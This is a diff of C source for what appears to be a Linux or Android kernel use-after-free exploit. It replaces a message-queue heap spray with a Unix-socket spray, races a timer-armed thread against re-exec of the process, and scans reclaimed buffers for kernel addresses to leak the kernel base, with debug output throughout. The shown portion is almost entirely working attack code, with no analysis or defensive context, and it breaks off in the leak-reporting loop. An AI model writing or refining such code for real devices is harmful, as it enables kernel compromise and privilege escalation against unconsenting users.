@@ -3,14 +3,12 @@
 #include <fcntl.h>
 #include <linux/filter.h>
 #include <pthread.h>
-#include <signal.h>
 #include <setjmp.h>
+#include <signal.h>
 #include <stdint.h>
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
-#include <sys/ipc.h>
-#include <sys/msg.h>
 #include <sys/socket.h>
 #include <sys/syscall.h>
 #include <sys/wait.h>
@@ -19,72 +17,58 @@
 #include <unistd.h>
 #include "text_offsets.h"
 
-#define NQ      8
-#define PL      0x1a0
-#define NODE_PL (0x120 - 0x30)
-#define ROUNDS  8
-#define ROUNDS_OUTER 2
+#define NSPK   32
+#define L512   0xb0
+#define L1K    0x140
+#define ROUNDS 24
+#define ROUNDS_OUTER 3
 #define P(...) do { char _b[160]; int _n = snprintf(_b, sizeof _b, __VA_ARGS__); if (_n > 0) write(1, _b, _n < (int)sizeof _b ? _n : (int)sizeof _b); } while (0)
 
-struct mb { long t; unsigned char m[PL]; };
-static int q[NQ];
+static int s5[NSPK][2], s1[NSPK][2];
 
-static sigjmp_buf jb;
-
-static void onsig(int s)
+static void onsig_die(int s)
 {
-	siglongjmp(jb, s ? s : 1);
-}
-
-static void probe(void)
-{
-	struct sock_filter code[1] = { BPF_STMT(BPF_RET | BPF_K, 0xffff) };
-	struct sock_fprog prog = { 1, code };
-	int fd, mq, r;
-
-#define TRY(label, expr) do { \
-	if (sigsetjmp(jb, 1) == 0) { errno = 0; r = (expr); P("probe %s=%d e=%d\n", label, r, errno); } \
-	else P("probe %s=BLOCKED\n", label); \
-} while (0)
-
-	TRY("mq_open", (int)syscall(__NR_mq_open, "df2q", O_CREAT | O_RDWR, 0600, NULL));
-	mq = r;
-	if (mq >= 0) {
-		char m[32];
-		memset(m, 0, sizeof m);
-		TRY("mq_send", (int)syscall(__NR_mq_timedsend, mq, m, 32, 1, NULL));
-		TRY("mq_recv", (int)syscall(__NR_mq_timedreceive, mq, m, 32, NULL, NULL));
-	}
-	TRY("msgget", msgget(IPC_PRIVATE, 0600 | IPC_CREAT));
-	TRY("setxattr", setxattr("/data/local/tmp", "user.df2", "A", 1, 0));
-	TRY("socket", socket(AF_INET, SOCK_DGRAM, 0));
-	fd = r;
-	if (fd >= 0) {
-		TRY("bpf", setsockopt(fd, SOL_SOCKET, SO_ATTACH_FILTER, &prog, sizeof prog));
-		close(fd);
-	}
-#undef TRY
+	char b[24];
+	int n = snprintf(b, sizeof b, "98260: SIGD %d\n", s);
+	write(1, b, n);
+	_exit(9);
 }
 
 static int spray_open(void)
 {
-	int i;
-	for (i = 0; i < NQ; i++) {
-		q[i] = msgget(IPC_PRIVATE, 0600 | IPC_CREAT);
-		if (q[i] < 0) { P("98260: msgget[%d] %s\n", i, strerror(errno)); return -1; }
-		if ((i & 7) == 7) P("98260: q=%d\n", i);
+	int i, v = 1 << 22;
+	for (i = 0; i < NSPK; i++) {
+		if (socketpair(AF_UNIX, SOCK_DGRAM, 0, s5[i]) < 0) return -1;
+		if (socketpair(AF_UNIX, SOCK_DGRAM, 0, s1[i]) < 0) return -1;
+		setsockopt(s5[i][0], SOL_SOCKET, SO_SNDBUF, &v, sizeof v);
+		setsockopt(s1[i][0], SOL_SOCKET, SO_SNDBUF, &v, sizeof v);
+		setsockopt(s5[i][1], SOL_SOCKET, SO_RCVBUF, &v, sizeof v);
+		setsockopt(s1[i][1], SOL_SOCKET, SO_RCVBUF, &v, sizeof v);
 	}
 	return 0;
 }
 
 static void spray_put(unsigned char v)
 {
-	struct mb b;
+	unsigned char b[L1K];
 	int i;
-	b.t = 1;
-	memset(b.m, v, PL);
-	memcpy(b.m, "DF2UAF", 6);
-	for (i = 0; i < NQ; i++) msgsnd(q[i], &b, PL, IPC_NOWAIT);
+	memset(b, v, L1K);
+	memcpy(b, "DF2UAF", 6);
+	for (i = 0; i < NSPK; i++) {
+		send(s5[i][0], b, L512, MSG_DONTWAIT);
+		send(s1[i][0], b, L1K, MSG_DONTWAIT);
+	}
+}
+
+static int scan_one(int fd, int len, unsigned char v, unsigned char *out)
+{
+	unsigned char b[L1K];
+	int n, k;
+	n = recv(fd, b, L1K, MSG_DONTWAIT);
+	if (n <= 0) return 0;
+	for (k = 8; k < n; k++)
+		if (b[k] != v) { memcpy(out, b, n); return n; }
+	return 0;
 }
 
 static void *thr(void *a)
@@ -100,18 +84,16 @@ static void *thr(void *a)
 	sev.sigev_notify = SIGEV_NONE;
 	memset(&its, 0, sizeof its);
 	its.it_value.tv_sec = 3600;
-
 	if (timer_create(CLOCK_THREAD_CPUTIME_ID, &sev, &t) == 0)
 		timer_settime(t, 0, &its, NULL);
 	execve("/proc/self/exe", argv, envp);
 	return NULL;
 }
 
-static int one_round(unsigned char v, int *hitq, unsigned char *out)
+static int one_round(unsigned char v, int *hit, unsigned char *out, int *hitlen)
 {
-	struct mb b;
 	pid_t p;
-	int i, r, k, diff;
+	int i, r, n;
 
 	p = fork();
 	if (p < 0) return -1;
@@ -123,7 +105,7 @@ static int one_round(unsigned char v, int *hitq, unsigned char *out)
 			pthread_join(th, NULL);
 		_exit(0);
 	}
-	for (r = 0; r < ROUNDS; r++) { spray_put(v); usleep(300); }
+	for (r = 0; r < ROUNDS; r++) { spray_put(v); usleep(400); }
 	for (r = 0; r < 100; r++) {
 		if (waitpid(p, NULL, WNOHANG) == p) break;
 		usleep(10000);
@@ -131,42 +113,39 @@ static int one_round(unsigned char v, int *hitq, unsigned char *out)
 	kill(p, SIGKILL);
 	waitpid(p, NULL, 0);
 
-	for (i = 0; i < NQ; i++) {
-		memset(&b, 0, sizeof b);
-		if (msgrcv(q[i], &b, PL, 0, IPC_NOWAIT) < 0) continue;
-		diff = 0;
-		for (k = NODE_PL; k < NODE_PL + 24; k++)
-			if (b.m[k] != v) { diff = 1; break; }
-		if (diff) { *hitq = i; memcpy(out, b.m, PL); return 1; }
+	for (i = 0; i < NSPK; i++) {
+		n = scan_one(s5[i][1], L512, v, out);
+		if (n) { *hit = i; *hitlen = n; return 1; }
+		n = scan_one(s1[i][1], L1K, v, out);
+		if (n) { *hit = i + 1000; *hitlen = n; return 2; }
 	}
 	return 0;
 }
 
 uint64_t uaf_leak_base(void)
 {
-	unsigned char *out = malloc(PL);
-	int hit, i, r, o, rc;
+	unsigned char *out = malloc(L1K);
 	uint64_t w, cand;
+	int hit, hl, i, r, o, rc;
 
-	signal(SIGSYS, onsig);
-	signal(SIGSEGV, onsig);
-	signal(SIGBUS, onsig);
-	P("98260: uaf v2 enter\n");
-	probe();
+	signal(SIGSYS, onsig_die);
+	signal(SIGSEGV, onsig_die);
+	signal(SIGBUS, onsig_die);
+	P("98260: uaf v3 enter\n");
 	if (!out) return 0;
 	rc = spray_open();
 	P("98260: spray %s\n", rc ? strerror(errno) : "ready");
 	if (rc) return 0;
 
 	for (r = 0; r < ROUNDS_OUTER; r++) {
-		hit = -1;
-		memset(out, 0, PL);
+		hit = -1; hl = 0;
+		memset(out, 0, L1K);
 		P("98260: round %d\n", r);
-		o = one_round((unsigned char)(0x41 + r), &hit, out);
+		o = one_round((unsigned char)(0x41 + r), &hit, out, &hl);
 		if (o < 0) { P("98260: fork %s\n", strerror(errno)); break; }
 		if (!o) { P("98260: r%d no hit\n", r); continue; }
-		P("98260: r%d HIT q=%d\n", r, hit);
-		for (i = 0; i < PL; i += 8) {
+		P("98260: r%d HIT q=%d len=0x%x %s\n", r, hit, hl, o == 1 ? "512" : "1k");
+		for (i = 0; i < hl; i += 8) {
 			memcpy(&w, out + i, 8);
 			if ((w >> 40) != 0xffffff) continue;
 			P("  +0x%03x %016llx\n", i, (unsigned long long)w);
